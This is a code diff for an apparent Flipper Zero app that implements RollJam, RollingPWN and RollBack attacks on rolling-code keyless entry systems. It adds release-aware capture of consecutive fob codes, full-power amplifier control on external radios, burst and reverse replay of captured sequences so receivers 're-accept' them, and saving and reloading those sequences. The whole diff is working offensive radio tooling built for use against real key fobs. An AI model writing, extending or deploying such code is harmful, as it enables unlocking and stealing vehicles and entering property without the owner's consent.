@@ -1,8 +1,12 @@
 #include "rolljam_receiver.h"
 #include "rolljam_radio_loader.h"
+#include "rolljam_cc1101_ext.h"
 #include <furi_hal_subghz.h>
 #include <furi_hal_rtc.h>
 #include <lib/subghz/devices/devices.h>
+#include <toolbox/stream/stream.h>
+#include <toolbox/stream/file_stream.h>
+#include <stdlib.h>
 
 #define CC_IOCFG0   0x02
 #define CC_FIFOTHR  0x03
@@ -388,6 +392,12 @@ static volatile float    g_rssi_threshold = 0.0f; // 0 dBm = nothing passes pre-
 static volatile bool     g_frame_strong   = false;
 static volatile uint32_t g_rssi_samples   = 0;
 
+// Continuous-capture arming. When false the RX ISR drops every edge (the scene is
+// between slots, waiting for the fob to be released) WITHOUT disturbing the
+// current target buffer, so the just-captured frame stays intact for decode +
+// cleanup. Set true by a fresh capture start and by the scene once release is seen.
+static volatile bool     g_capture_armed  = true;
+
 void rolljam_capture_sample_rssi(RollJamApp* app) {
     if(!app->raw_capture_active || !app->radio_device) return;
     float r = subghz_devices_get_rssi(app->radio_device);
@@ -403,10 +413,17 @@ void rolljam_capture_sample_rssi(RollJamApp* app) {
         return;
     }
 
-    // A frame is "strong" only if, DURING recording, RSSI beats the fixed
-    // jammer-peak threshold. Noise / jammer leakage (<= its own measured peak)
-    // can't reach it; a fob pressed close, on-frequency, does.
-    if(g_cap.state == CapRecording && r > g_rssi_threshold) g_frame_strong = true;
+    // A frame is "strong" if RSSI beats the fixed jammer-peak threshold while a
+    // frame is being recorded OR has just completed. Noise / jammer leakage
+    // (<= its own measured peak) can't reach it; a fob pressed close, on-freq,
+    // does. CapDone is included because a fob frame can be shorter than this
+    // ~10ms sampler's interval: the sampler could tick only AFTER the frame
+    // closed, and the fob keeps transmitting into that window, so restricting
+    // to CapRecording alone false-rejected genuinely strong brief captures.
+    // g_frame_strong is reset at each new frame start (RX ISR), so a strong
+    // reading can never authorise a LATER frame.
+    if((g_cap.state == CapRecording || g_cap.state == CapDone) && r > g_rssi_threshold)
+        g_frame_strong = true;
 }
 
 float rolljam_capture_get_rssi(void) {
@@ -420,11 +437,38 @@ bool rolljam_capture_seed_ready(void) {
     return g_rssi_samples > (uint32_t)RJ_SEED_SAMPLES;
 }
 
+void rolljam_capture_set_armed(bool armed) {
+    g_capture_armed = armed;
+}
+
+// Point the live RX at a new slot and reset the frame state, WITHOUT restarting
+// RX (so the one-time squelch seed persists across the whole N-code sequence).
+void rolljam_capture_retarget(RawSignal* target) {
+    if(!target) return;
+    target->size           = 0;
+    target->valid          = false;
+    g_cap.target           = target;
+    g_cap.state            = CapWaiting;
+    g_cap.valid_count      = 0;
+    g_cap.total_count      = 0;
+    g_cap.continuous_count = 0;
+    g_frame_strong         = false;
+}
+
+// True while the fob is actively transmitting (RSSI above the seeded squelch).
+// The scene polls this to wait for the key to be RELEASED before arming the next
+// slot, so one long press can't fill two slots with the same rolling counter.
+bool rolljam_capture_signal_present(void) {
+    return (g_rssi_samples > (uint32_t)RJ_SEED_SAMPLES) && (g_rssi_now > g_rssi_threshold);
+}
+
 static void capture_rx_callback(bool level, uint32_t duration, void* context) {
     RollJamApp* app = context;
 
     if(!app->raw_capture_active) return;
     if(g_cap.state == CapDone)   return;
+    // Disarmed between slots: ignore every edge, leave the current buffer alone.
+    if(!g_capture_armed)         return;
 
     g_cap.callback_count++;
 
@@ -512,6 +556,12 @@ void rolljam_radio_open(RollJamApp* app) {
                                 RollJamRadioInternal;
     app->radio_device = rolljam_radio_loader_set(NULL, type);
     app->radio_is_external = rolljam_radio_loader_is_external(app->radio_device);
+    // Mark whether the attached external module has an MCU-controlled PA (TX_EN on
+    // PC3). Flux Capacitor and Horizon 433 Pro both expose the E07-433M20S TX_EN
+    // line. This gates the replay-TX amp in rolljam_tx_one for ALL modes (RollJam,
+    // RollingPWN, RollBack) — not just the RollJam attack scene, which sets it too.
+    rolljam_ext_set_flux_capacitor(
+        app->hw_index == HwIndex_FluxCapacitor || app->hw_index == HwIndex_Horizon);
     subghz_devices_reset(app->radio_device);
     subghz_devices_idle(app->radio_device);
     FURI_LOG_I(TAG, "Radio open: %s", app->radio_is_external ? "EXTERNAL" : "INTERNAL");
@@ -561,6 +611,7 @@ static void rolljam_capture_start_target(RollJamApp* app, RawSignal* target) {
     g_rssi_threshold = 0.0f;    // nothing passes until seeding completes
     g_frame_strong   = false;
     g_rssi_samples   = 0;
+    g_capture_armed  = true;
 
     target->size  = 0;
     target->valid = false;
@@ -749,8 +800,14 @@ static bool rolljam_tx_one(RollJamApp* app, RawSignal* signal) {
     g_tx.size  = signal->size;
     g_tx.index = 0;
 
+    // Assert the module PA (TX_EN/PC3) only for the external-radio transmit, so an
+    // amp-capable module (Flux Cap / Horizon) replays at full power. No-op on the
+    // internal radio or a non-amp module.
+    if(app->radio_is_external) rolljam_ext_amp_tx(true);
+
     if(!subghz_devices_start_async_tx(app->radio_device, tx_feed, NULL)) {
         FURI_LOG_E(TAG, "TX: start failed");
+        if(app->radio_is_external) rolljam_ext_amp_tx(false);
         subghz_devices_idle(app->radio_device);
         return false;
     }
@@ -763,6 +820,7 @@ static bool rolljam_tx_one(RollJamApp* app, RawSignal* signal) {
         }
     }
     subghz_devices_stop_async_tx(app->radio_device);
+    if(app->radio_is_external) rolljam_ext_amp_tx(false);
     return true;
 }
 
@@ -782,13 +840,15 @@ void rolljam_transmit_signal(RollJamApp* app, RawSignal* signal) {
         FURI_LOG_E(TAG, "TX: no valid signal");
         return;
     }
-    FURI_LOG_I(TAG, "TX: %d samples at %lu Hz (3x)", (int)signal->size, app->frequency);
+    uint8_t reps = app->tx_burst ? app->tx_burst : 3;
+    FURI_LOG_I(TAG, "TX: %d samples at %lu Hz (%dx)", (int)signal->size, app->frequency, (int)reps);
 
     rolljam_tx_setup(app);
-    for(int tx_repeat = 0; tx_repeat < 3; tx_repeat++) {
+    for(uint8_t tx_repeat = 0; tx_repeat < reps; tx_repeat++) {
         if(!rolljam_tx_one(app, signal)) break;
-        FURI_LOG_I(TAG, "TX: repeat %d done (%d/%d)", tx_repeat, (int)g_tx.index, (int)signal->size);
-        if(tx_repeat < 2) furi_delay_ms(50);
+        FURI_LOG_I(TAG, "TX: repeat %d/%d done (%d/%d)",
+                   (int)(tx_repeat + 1), (int)reps, (int)g_tx.index, (int)signal->size);
+        if(tx_repeat + 1 < reps) furi_delay_ms(50);
     }
     subghz_devices_idle(app->radio_device);
     FURI_LOG_I(TAG, "TX: all repeats done");
@@ -799,21 +859,62 @@ void rolljam_pwn_replay(RollJamApp* app) {
         FURI_LOG_E(TAG, "PWN replay: nothing captured");
         return;
     }
-    FURI_LOG_I(TAG, "PWN replay: %d codes in sequence", (int)app->pwn_captured);
+    uint8_t  burst = app->tx_burst ? app->tx_burst : 1;
+    uint32_t gap   = app->tx_gap_ms ? app->tx_gap_ms : 40;
+    FURI_LOG_I(TAG, "PWN replay: %d codes x%d burst, %lums gap",
+               (int)app->pwn_captured, (int)burst, (unsigned long)gap);
     rolljam_tx_setup(app);
 
     // RollingPWN / RollBack: replay the captured consecutive codes back-to-back,
-    // in the ORIGINAL order, so the receiver's rolling-counter window re-accepts them.
+    // in the ORIGINAL order, so the receiver's rolling-counter window re-accepts
+    // them. Each code is sent `burst` times (the receiver dedups the repeats on
+    // counter, exactly as it does a real fob's redundant frames) so one dropped
+    // frame can't break the consecutive run; codes are `gap` ms apart.
     for(uint8_t i = 0; i < app->pwn_captured && i < ROLLJAM_PWN_MAX; i++) {
         RawSignal* s = &app->pwn_seq[i];
         if(!s->valid || s->size == 0) continue;
-        rolljam_tx_one(app, s);
-        FURI_LOG_I(TAG, "PWN replay: sent code %d/%d (%d samples)",
-                   (int)(i + 1), (int)app->pwn_captured, (int)s->size);
-        furi_delay_ms(40);
+        for(uint8_t b = 0; b < burst; b++) {
+            rolljam_tx_one(app, s);
+            if(b + 1 < burst) furi_delay_ms(20);
+        }
+        FURI_LOG_I(TAG, "PWN replay: sent code %d/%d x%d (%d samples)",
+                   (int)(i + 1), (int)app->pwn_captured, (int)burst, (int)s->size);
+        if(i + 1 < app->pwn_captured) furi_delay_ms(gap);
     }
     subghz_devices_idle(app->radio_device);
     FURI_LOG_I(TAG, "PWN replay: sequence done");
+}
+
+void rolljam_rollback_replay(RollJamApp* app, bool reverse, uint8_t repeat) {
+    if(app->pwn_captured == 0) {
+        FURI_LOG_E(TAG, "RollBack replay: nothing captured");
+        return;
+    }
+    if(repeat == 0) repeat = 1;
+    uint8_t  burst = app->tx_burst ? app->tx_burst : 1;
+    uint32_t gap   = app->tx_gap_ms ? app->tx_gap_ms : 40;
+    FURI_LOG_I(TAG, "RollBack replay: %d codes x%d pass x%d burst %lums gap (%s)",
+               (int)app->pwn_captured, (int)repeat, (int)burst, (unsigned long)gap,
+               reverse ? "reverse" : "forward");
+    rolljam_tx_setup(app);
+
+    for(uint8_t r = 0; r < repeat; r++) {
+        for(uint8_t k = 0; k < app->pwn_captured && k < ROLLJAM_PWN_MAX; k++) {
+            uint8_t i = reverse ? (uint8_t)(app->pwn_captured - 1 - k) : k;
+            RawSignal* s = &app->pwn_seq[i];
+            if(!s->valid || s->size == 0) continue; // skip invalid/empty slots
+            for(uint8_t b = 0; b < burst; b++) {
+                rolljam_tx_one(app, s);
+                if(b + 1 < burst) furi_delay_ms(20);
+            }
+            FURI_LOG_I(TAG, "RollBack replay: pass %d slot %d x%d (%d samples)",
+                       (int)(r + 1), (int)i, (int)burst, (int)s->size);
+            if(k + 1 < app->pwn_captured) furi_delay_ms(gap);
+        }
+        if(r + 1 < repeat) furi_delay_ms(gap + 40);
+    }
+    subghz_devices_idle(app->radio_device);
+    FURI_LOG_I(TAG, "RollBack replay: done");
 }
 
 static void rolljam_write_sub(RollJamApp* app, RawSignal* signal, const char* path) {
@@ -901,4 +1002,174 @@ void rolljam_pwn_save_all(RollJamApp* app) {
         furi_string_free(path);
     }
     FURI_LOG_I(TAG, "PWN save: wrote %d files", (int)app->pwn_captured);
+}
+
+void rolljam_rb_save_seq(RollJamApp* app) {
+    if(app->pwn_captured == 0) {
+        FURI_LOG_E(TAG, "RB save: nothing captured");
+        return;
+    }
+
+    DateTime dt;
+    furi_hal_rtc_get_datetime(&dt);
+    FuriString* path = furi_string_alloc_printf(
+        "/ext/subghz/RB_%04d%02d%02d_%02d%02d%02d.sub",
+        dt.year, dt.month, dt.day, dt.hour, dt.minute, dt.second);
+
+    FURI_LOG_I(TAG, "RB save: %s", furi_string_get_cstr(path));
+
+    Storage* storage = furi_record_open(RECORD_STORAGE);
+    storage_simply_mkdir(storage, "/ext/subghz");
+    File* file = storage_file_alloc(storage);
+
+    if(storage_file_open(file, furi_string_get_cstr(path), FSAM_WRITE, FSOM_CREATE_ALWAYS)) {
+        FuriString* line = furi_string_alloc();
+
+        furi_string_set(line, "Filetype: Flipper SubGhz RAW File\n");
+        storage_file_write(file, furi_string_get_cstr(line), furi_string_size(line));
+        furi_string_printf(line, "Version: 1\n");
+        storage_file_write(file, furi_string_get_cstr(line), furi_string_size(line));
+        furi_string_printf(line, "Frequency: %lu\n", app->frequency);
+        storage_file_write(file, furi_string_get_cstr(line), furi_string_size(line));
+
+        const char* pname;
+        switch(app->mod_index) {
+        case ModIndex_AM270: pname = "FuriHalSubGhzPresetOok270Async";     break;
+        case ModIndex_FM238: pname = "FuriHalSubGhzPreset2FSKDev238Async"; break;
+        case ModIndex_FM476: pname = "FuriHalSubGhzPreset2FSKDev476Async"; break;
+        default:             pname = "FuriHalSubGhzPresetOok650Async";     break;
+        }
+        furi_string_printf(line, "Preset: %s\n", pname);
+        storage_file_write(file, furi_string_get_cstr(line), furi_string_size(line));
+        furi_string_printf(line, "Protocol: RAW\n");
+        storage_file_write(file, furi_string_get_cstr(line), furi_string_size(line));
+
+        bool first = true;
+        for(uint8_t f = 0; f < app->pwn_captured && f < ROLLJAM_PWN_MAX; f++) {
+            RawSignal* s = &app->pwn_seq[f];
+            if(!s->valid || s->size == 0) continue;
+
+            // Inter-frame delimiter: 30 ms of silence (negative = off level).
+            // Our loader splits frames on it; stock Flipper plays it as a gap.
+            if(!first) {
+                furi_string_printf(line, "RAW_Data: %d\n", -RB_GAP_SENTINEL);
+                storage_file_write(file, furi_string_get_cstr(line), furi_string_size(line));
+            }
+            first = false;
+
+            size_t i = 0;
+            while(i < s->size) {
+                furi_string_set(line, "RAW_Data:");
+                size_t end = i + 512;
+                if(end > s->size) end = s->size;
+                for(; i < end; i++)
+                    furi_string_cat_printf(line, " %d", s->data[i]);
+                furi_string_cat(line, "\n");
+                storage_file_write(file, furi_string_get_cstr(line), furi_string_size(line));
+            }
+        }
+        furi_string_free(line);
+        FURI_LOG_I(TAG, "RB save: wrote %d frames", (int)app->pwn_captured);
+    } else {
+        FURI_LOG_E(TAG, "RB save: open failed");
+    }
+
+    storage_file_close(file);
+    storage_file_free(file);
+    furi_record_close(RECORD_STORAGE);
+    furi_string_free(path);
+}
+
+bool rolljam_rb_load_seq(RollJamApp* app, const char* path) {
+    Storage* storage = furi_record_open(RECORD_STORAGE);
+    Stream* stream = file_stream_alloc(storage);
+
+    // Start from a clean sequence buffer.
+    for(uint8_t i = 0; i < ROLLJAM_PWN_MAX; i++) {
+        memset(&app->pwn_seq[i], 0, sizeof(RawSignal));
+    }
+
+    uint8_t frames = 0; // completed frames
+    size_t cur = 0; // samples in the frame currently being filled
+    bool opened = file_stream_open(stream, path, FSAM_READ, FSOM_OPEN_EXISTING);
+
+    if(opened) {
+        FuriString* line = furi_string_alloc();
+        while(stream_read_line(stream, line)) {
+            const char* c = furi_string_get_cstr(line);
+
+            if(strncmp(c, "Frequency:", 10) == 0) {
+                app->frequency = (uint32_t)strtoul(c + 10, NULL, 10);
+            } else if(strncmp(c, "Preset:", 7) == 0) {
+                if(strstr(c, "Ook270")) {
+                    app->mod_index = ModIndex_AM270;
+                } else if(strstr(c, "2FSKDev238")) {
+                    app->mod_index = ModIndex_FM238;
+                } else if(strstr(c, "2FSKDev476")) {
+                    app->mod_index = ModIndex_FM476;
+                } else {
+                    app->mod_index = ModIndex_AM650;
+                }
+            } else if(strncmp(c, "RAW_Data:", 9) == 0) {
+                const char* p = c + 9;
+
+                // A frame boundary is a RAW_Data line holding ONLY the gap
+                // sentinel (that is exactly how rolljam_rb_save_seq writes it).
+                // A sentinel-magnitude value that appears among real samples on
+                // a data line is therefore read as data, not a boundary.
+                char* e1;
+                long first = strtol(p, &e1, 10);
+                bool lone_sentinel = false;
+                if(e1 != p && (first == RB_GAP_SENTINEL || first == -RB_GAP_SENTINEL)) {
+                    char* e2;
+                    strtol(e1, &e2, 10);
+                    if(e2 == e1) lone_sentinel = true; // no second token on the line
+                }
+
+                if(lone_sentinel) {
+                    // Frame boundary: finalise the current frame.
+                    if(cur >= 20 && frames < ROLLJAM_PWN_MAX) {
+                        app->pwn_seq[frames].size = cur;
+                        app->pwn_seq[frames].valid = true;
+                        frames++;
+                    }
+                    cur = 0;
+                } else {
+                    while(1) {
+                        char* endp;
+                        long v = strtol(p, &endp, 10);
+                        if(endp == p) break; // no more integers on this line
+                        p = endp;
+                        if(frames >= ROLLJAM_PWN_MAX) continue; // sequence buffer full
+                        if(cur < RAW_SIGNAL_MAX_SIZE) { // clamp oversize frames
+                            app->pwn_seq[frames].data[cur++] = (int16_t)v;
+                        }
+                    }
+                }
+            }
+        }
+        // Finalise the trailing frame (files have no sentinel after the last).
+        if(cur >= 20 && frames < ROLLJAM_PWN_MAX) {
+            app->pwn_seq[frames].size = cur;
+            app->pwn_seq[frames].valid = true;
+            frames++;
+        }
+        furi_string_free(line);
+    } else {
+        FURI_LOG_E(TAG, "RB load: open failed %s", path);
+    }
+
+    stream_free(stream);
+    furi_record_close(RECORD_STORAGE);
+
+    if(frames == 0) {
+        FURI_LOG_E(TAG, "RB load: no valid frames in %s", path);
+        return false;
+    }
+
+    app->pwn_captured = frames;
+    app->pwn_target = frames;
+    app->rb_hold_slot = frames - 1;
+    FURI_LOG_I(TAG, "RB load: %d frames from %s", (int)frames, path);
+    return true;
 }
